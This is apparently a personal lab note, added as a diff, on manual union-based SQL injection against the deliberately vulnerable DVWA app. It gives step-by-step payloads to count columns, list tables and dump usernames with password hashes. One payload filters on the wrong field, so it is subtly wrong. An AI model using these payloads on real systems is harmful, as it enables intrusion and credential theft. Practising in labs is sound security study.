@@ -1,0 +1,40 @@
+- Started with union attacks and doing basic steps first like finding columns and database all manually first 
+# All this was done on DVWA security low , normal sqli 
+# injectable parameter was Id
+
+- step 1
+- checked column no.s 
+  payload - 1'order by (no. of column to check if it is there)-- - 
+
+- now checked for union based injection
+
+- payloads-
+  1'union select 1,2-- - (1,2 was used since using order by told us that there were 2 columns available)
+  1'union select user(),database()-- - (to get username and databases available)
+  1'union select 'VISIBLE',database()-- - (to check if that database is sqli injectable wherever 'VISIBLE' appears in firstname)
+
+  # Available Information 
+   database DVWA is injectable 
+   Returned columns 2
+   union queries are working 
+   2 columns are firstname and surname
+
+
+- step 2
+
+# now we check for available tables ( we got users table here aside from guestbook and one other which is irrealavent)
+ - payload used
+   1'union select null,table_name from information_schema.tables where table_schema=database()-- -
+   (first column is set to null and second column is where tables will be reflected)
+
+# now we got users table from it and we print out the number of columns from it 
+ - payload used 
+   1'union select null,column_name from information_schema.columns where column_name='users'-- -
+   (first column is set to null and second column is where all column fields will be reflected)
+
+# we got 2 useful columns user and password , we concat them and show output in 2nd column
+ - payload used
+  1'union select null,concat(user,':',password) from users-- -
+  (gives us username and password hashes in format of smithy:5f4dcc3b5aa765d61d8327deb882cf99)
+
+
